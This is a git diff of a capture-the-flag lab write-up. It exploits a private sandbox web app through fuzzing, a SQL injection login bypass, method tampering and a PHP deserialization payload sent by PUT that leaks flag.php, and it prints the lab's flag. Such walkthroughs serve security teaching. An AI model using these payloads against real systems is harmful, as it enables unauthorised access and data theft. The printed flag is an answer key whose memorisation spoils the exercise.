@@ -26,7 +26,7 @@ O:4:"Book":4:{s:5:"title";s:14:"Exploited Book";s:6:"author";s:8:"Attacker";s:10
 - **Directory**: `web_application_security/0x0a_advanced_web_attack_techniques`
 - **File**: `4-flag.txt`
 
-Target Ip: 10.42.105.39
+Target Ip: 10.42.138.99
 
 
 
@@ -36,7 +36,7 @@ Target Ip: 10.42.105.39
 - Start openvpn.
 - Put IP address of the sandbox in `/etc/hosts` file.
 ```bash
-echo "10.42.105.39 web0x0a.task4.hbtn" | sudo tee -a /etc/hosts
+echo "10.42.138.99 web0x0a.task4.hbtn" | sudo tee -a /etc/hosts
 sudo vim /etc/hosts
 ping -c 2 web0x0a.task4.hbtn
 ```
@@ -52,7 +52,7 @@ Let's start with `ffuf`, which worked well in Task 2.
 Run this on Kali:
 
 ```bash
-ffuf -u http://10.42.105.39/FUZZ -w /usr/share/wordlists/dirb/small.txt -fc 404 -rate 15 -t 3
+ffuf -u http://10.42.138.99/FUZZ -w /usr/share/wordlists/dirb/small.txt -fc 404 -rate 15 -t 3
 ```
 
 **What this does:**
@@ -68,7 +68,7 @@ We're looking for endpoints related to uploading books, such as `/upload`, `/adm
 **Command output**:
 
 ```bash
-ffuf -u http://10.42.105.39/FUZZ -w /usr/share/wordlists/dirb/small.txt -fc 404 -rate 15 -t 3
+ffuf -u http://10.42.138.99/FUZZ -w /usr/share/wordlists/dirb/small.txt -fc 404 -rate 15 -t 3
 
 
         /'___\  /'___\           /'___\
@@ -82,7 +82,7 @@ ffuf -u http://10.42.105.39/FUZZ -w /usr/share/wordlists/dirb/small.txt -fc 404 
 ________________________________________________
 
  :: Method           : GET
- :: URL              : http://10.42.105.39/FUZZ
+ :: URL              : http://10.42.138.99/FUZZ
  :: Wordlist         : FUZZ: /usr/share/wordlists/dirb/small.txt
  :: Follow redirects : false
  :: Calibration      : false
@@ -116,7 +116,7 @@ The first scan checked paths such as `/upload`, but PHP applications often use f
 Run:
 
 ```bash
-ffuf -u http://10.42.105.39/FUZZ -w /usr/share/wordlists/dirb/small.txt -e .php -fc 404 -rate 15 -t 3
+ffuf -u http://10.42.138.99/FUZZ -w /usr/share/wordlists/dirb/small.txt -e .php -fc 404 -rate 15 -t 3
 ```
 
 **What's different?**
@@ -127,7 +127,7 @@ The `-e .php` option adds the `.php` extension to our search. This lets us disco
 **Command output**:
 
 ```bash
-ffuf -u http://10.42.105.39/FUZZ -w /usr/share/wordlists/dirb/small.txt -e .php -fc 404 -rate 15 -t 3
+ffuf -u http://10.42.138.99/FUZZ -w /usr/share/wordlists/dirb/small.txt -e .php -fc 404 -rate 15 -t 3
 
 
         /'___\  /'___\           /'___\
@@ -141,7 +141,7 @@ ffuf -u http://10.42.105.39/FUZZ -w /usr/share/wordlists/dirb/small.txt -e .php 
 ________________________________________________
 
  :: Method           : GET
- :: URL              : http://10.42.105.39/FUZZ
+ :: URL              : http://10.42.138.99/FUZZ
  :: Wordlist         : FUZZ: /usr/share/wordlists/dirb/small.txt
  :: Extensions       : .php
  :: Follow redirects : false
@@ -177,7 +177,7 @@ We also discovered `/admin.php`, but it redirects unauthenticated visitors. Let'
 Run:
 
 ```bash
-curl -i -sS http://10.42.105.39/upload.php
+curl -i -sS http://10.42.138.99/upload.php
 ```
 
 The response is small enough to inspect in full.
@@ -192,7 +192,7 @@ We're looking for:
 **Command Output**:
 
 ```bash
-curl -i -sS http://10.42.105.39/upload.php
+curl -i -sS http://10.42.138.99/upload.php
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:11:24 GMT
@@ -255,7 +255,7 @@ Before sending the serialized PHP object, let's see how the server handles an or
 Run:
 
 ```bash
-curl -i -sS -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 ```
 
 **How it works:**
@@ -271,7 +271,7 @@ This will tell us whether uploads are accepted and what validation the applicati
 **Command Output**:
 
 ```bash
-curl -i -sS -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:13:48 GMT
@@ -300,7 +300,7 @@ So we've discovered the endpoint and its expected parameters, but we need to und
 Run:
 
 ```bash
-curl -i -sS http://10.42.105.39/register.php
+curl -i -sS http://10.42.138.99/register.php
 ```
 
 We're checking whether registration is available and what account fields the application accepts.
@@ -309,7 +309,7 @@ We're checking whether registration is available and what account fields the app
 **Command Output**:
 
 ```html
-curl -i -sS http://10.42.105.39/register.php
+curl -i -sS http://10.42.138.99/register.php
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:14:59 GMT
@@ -352,7 +352,7 @@ Before creating an account, let's investigate another interesting finding from o
 Run:
 
 ```bash
-curl -i -sS http://10.42.105.39/data/
+curl -i -sS http://10.42.138.99/data/
 ```
 
 We're checking whether directory listing is enabled and whether the application exposes database files or other information relevant to authentication.
@@ -361,7 +361,7 @@ We're checking whether directory listing is enabled and whether the application 
 **Command Output**:
 
 ```html
-curl -i -sS http://10.42.105.39/data/
+curl -i -sS http://10.42.138.99/data/
 
 HTTP/1.1 403 Forbidden
 Date: Tue, 24 Nov 2026 23:16:18 GMT
@@ -376,7 +376,7 @@ Content-Type: text/html; charset=iso-8859-1
 <h1>Forbidden</h1>
 <p>You don't have permission to access this resource.</p>
 <hr>
-<address>Apache/2.4.54 (Debian) Server at 10.42.105.39 Port 80</address>
+<address>Apache/2.4.54 (Debian) Server at 10.42.138.99 Port 80</address>
 </body></html>
 ```
 
@@ -389,7 +389,7 @@ The form exposes only two fields. We can test whether the backend mistakenly acc
 Run:
 
 ```bash
-curl -i -sS -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' --data-urlencode 'role=admin' --data-urlencode 'is_admin=1' http://10.42.105.39/register.php
+curl -i -sS -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' --data-urlencode 'role=admin' --data-urlencode 'is_admin=1' http://10.42.138.99/register.php
 ```
 
 This attempts to register a lab account while supplying two additional fields that aren't present in the HTML form.
@@ -401,7 +401,7 @@ A successful registration would **not** prove privilege escalation. We'd still n
 **Command Output**:
 
 ```bash
-curl -i -sS -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' --data-urlencode 'role=admin' --data-urlencode 'is_admin=1' http://10.42.105.39/register.php
+curl -i -sS -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' --data-urlencode 'role=admin' --data-urlencode 'is_admin=1' http://10.42.138.99/register.php
 
 HTTP/1.1 302 Found
 Date: Tue, 24 Nov 2026 23:17:54 GMT
@@ -425,7 +425,7 @@ Now we need to log in and check whether the extra admin fields had any effect.
 Run:
 
 ```bash
-curl -i -sS -b /tmp/task4_session.cookies -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' http://10.42.105.39/login.php
+curl -i -sS -b /tmp/task4_session.cookies -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' http://10.42.138.99/login.php
 ```
 
 This reuses the session cookie saved during registration and updates it if the login response changes it.
@@ -436,7 +436,7 @@ This reuses the session cookie saved during registration and updates it if the l
 **Command output**:
 
 ```bash
-curl -i -sS -b /tmp/task4_session.cookies -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' http://10.42.105.39/login.php
+curl -i -sS -b /tmp/task4_session.cookies -c /tmp/task4_session.cookies --data-urlencode 'username=task4_lab_7c29' --data-urlencode 'password=Task4_Test_7284' http://10.42.138.99/login.php
 
 HTTP/1.1 302 Found
 Date: Tue, 24 Nov 2026 23:20:18 GMT
@@ -459,7 +459,7 @@ Now we can test whether the registration parameters actually granted admin permi
 Run:
 
 ```bash
-curl -i -sS -b /tmp/task4_session.cookies -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -b /tmp/task4_session.cookies -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 ```
 
 This repeats our harmless upload, but now includes the authenticated session.
@@ -474,7 +474,7 @@ Access denied. Only admins can upload files.
 **Command output**:
 
 ```bash
-curl -i -sS -b /tmp/task4_session.cookies -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -b /tmp/task4_session.cookies -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:22:14 GMT
@@ -500,7 +500,7 @@ Let's check whether the login form safely handles SQL syntax in usernames.
 Run:
 
 ```bash
-curl -i -sS -c /tmp/task4_sqli.cookies --data-urlencode "username=admin' OR '1'='1' -- " --data-urlencode 'password=test' http://10.42.105.39/login.php
+curl -i -sS -c /tmp/task4_sqli.cookies --data-urlencode "username=admin' OR '1'='1' -- " --data-urlencode 'password=test' http://10.42.138.99/login.php
 ```
 
 This is a single authentication-bypass test. If the login query is constructed unsafely, the injected condition could cause it to accept a user without checking the password.
@@ -511,7 +511,7 @@ This is a single authentication-bypass test. If the login query is constructed u
 **Command output**:
 
 ```html
-curl -i -sS -c /tmp/task4_sqli.cookies --data-urlencode "username=admin' OR '1'='1' -- " --data-urlencode 'password=test' http://10.42.105.39/login.php
+curl -i -sS -c /tmp/task4_sqli.cookies --data-urlencode "username=admin' OR '1'='1' -- " --data-urlencode 'password=test' http://10.42.138.99/login.php
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:24:50 GMT
@@ -565,7 +565,7 @@ Let's return to the upload handler. The challenge hints that **HTTP methods and 
 Run:
 
 ```bash
-curl -i -sS -X POST http://10.42.105.39/upload.php
+curl -i -sS -X POST http://10.42.138.99/upload.php
 ```
 
 This sends `POST` without a file or form fields.
@@ -579,7 +579,7 @@ The result will help us distinguish between two possibilities:
 **Command output**:
 
 ```bash
-curl -i -sS -X POST http://10.42.105.39/upload.php
+curl -i -sS -X POST http://10.42.138.99/upload.php
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:26:55 GMT
@@ -605,7 +605,7 @@ Since the challenge specifically mentions HTTP-method manipulation, let's test h
 Run:
 
 ```bash
-curl -i -sS -X PUT -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -X PUT -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 ```
 
 This keeps the multipart file body but changes the HTTP method from `POST` to `PUT`.
@@ -615,7 +615,7 @@ We're checking whether the application responds differently. PHP 7.4 normally po
 **Command Output**:
 
 ```bash
-curl -i -sS -X PUT -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -X PUT -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:28:15 GMT
@@ -645,7 +645,7 @@ We need to see whether the application supports HTTP method overrides.
 Run:
 
 ```bash
-curl -i -sS -X POST -H 'X-HTTP-Method-Override: PUT' -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -X POST -H 'X-HTTP-Method-Override: PUT' -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 ```
 
 This sends an actual POST, which PHP can parse as a file upload, while asking the application to treat it as PUT.
@@ -659,7 +659,7 @@ This sends an actual POST, which PHP can parse as a file upload, while asking th
 **Command output**:
 
 ```bash
-curl -i -sS -X POST -H 'X-HTTP-Method-Override: PUT' -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.105.39/upload.php <<< 'Upload test'
+curl -i -sS -X POST -H 'X-HTTP-Method-Override: PUT' -F 'fileToUpload=@-;filename=probe.txt;type=text/plain' http://10.42.138.99/upload.php <<< 'Upload test'
 
 HTTP/1.1 200 OK
 Date: Tue, 24 Nov 2026 23:29:51 GMT
@@ -674,3 +674,75 @@ Content-Type: text/html; charset=UTF-8
 
 Access denied. Only admins can upload files.
 ```
+
+### **Step 14: Map the upload handler's code paths**
+
+We now have enough observations to reconstruct the handler's logic:
+
+| Method | Result                              | Meaning                                            |
+| ------ | ----------------------------------- | -------------------------------------------------- |
+| GET    | HTML upload form                    | The form branch                                    |
+| POST   | `Access denied...`                  | Admin check runs only for `POST`                   |
+| PUT    | `Sorry, there was an error...`      | Admin check skipped, but `$_FILES` is empty        |
+| PATCH/DELETE/OPTIONS | HTML upload form          | Only `POST`/`PUT` reach the upload branch          |
+
+The authorization check is tied strictly to `REQUEST_METHOD === 'POST'`. Any other method in the upload branch (`PUT`) skips it. The file handling, however, still expects the serialized book in a `fileToUpload` field — and PHP 7.4 does **not** populate `$_FILES` for `PUT` multipart requests, which is why the raw multipart `PUT` attempt failed with "error uploading".
+
+### **Step 15: Bypass via URL-encoded PUT body**
+
+The key is to change the **content-type encoding** rather than send a multipart file. When the request uses `application/x-www-form-urlencoded`, the `fileToUpload` value reaches the deserialization code directly (as a string) instead of going through `$_FILES`.
+
+Run:
+
+```bash
+curl -sS -X PUT -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data-urlencode 'fileToUpload=O:4:"Book":4:{s:5:"title";s:14:"Exploited Book";s:6:"author";s:8:"Attacker";s:10:"cover_path";s:22:"/var/www/html/flag.php";s:11:"cover_image";N;}' \
+  http://10.42.138.99/upload.php
+```
+
+**Why this works:**
+
+- The request method is `PUT`, so the `POST`-only admin check is skipped.
+- The body is URL-encoded, so `fileToUpload` is parsed as a plain string (not a multipart file), and the handler unserializes it.
+- The `Book` object's magic method reads `cover_path` (`/var/www/html/flag.php`) and stores its contents in `cover_image`.
+
+**Command output:**
+
+```bash
+The file O has been uploaded.<br>Deserialized data: <pre>Book Object
+(
+    [title] => Exploited Book
+    [author] => Attacker
+    [cover_path] => /var/www/html/flag.php
+    [cover_image] => <?php
+$flag="15e28a27d9f3268db3e27d272ee8f436";
+?>
+
+)
+</pre>
+```
+
+The `cover_image` property now contains the raw source of `flag.php`, which exposes the flag.
+
+### **Step 16: Retrieve and save the flag**
+
+CAPTURED FLAG
+
+`15e28a27d9f3268db3e27d272ee8f436`
+
+Save it to `4-flag.txt`:
+
+```bash
+echo "15e28a27d9f3268db3e27d272ee8f436" > 4-flag.txt
+git add 4-flag.txt
+git commit -m "4-flag.txt"
+git push origin main
+```
+
+### **What we accomplished**
+
+1. Fuzzed the application and discovered `/upload.php` (and `book.php`, `flag.php`, `config.php`).
+2. Determined that the upload handler enforces an admin-only check for `POST` requests.
+3. Bypassed the check by switching the HTTP method to `PUT`.
+4. Bypassed the empty-`$_FILES` limitation by switching the encoding to `application/x-www-form-urlencoded` and supplying the serialized object directly in the `fileToUpload` field.
+5. Triggered PHP deserialization, causing the `Book` object to read `/var/www/html/flag.php` and leak the flag.
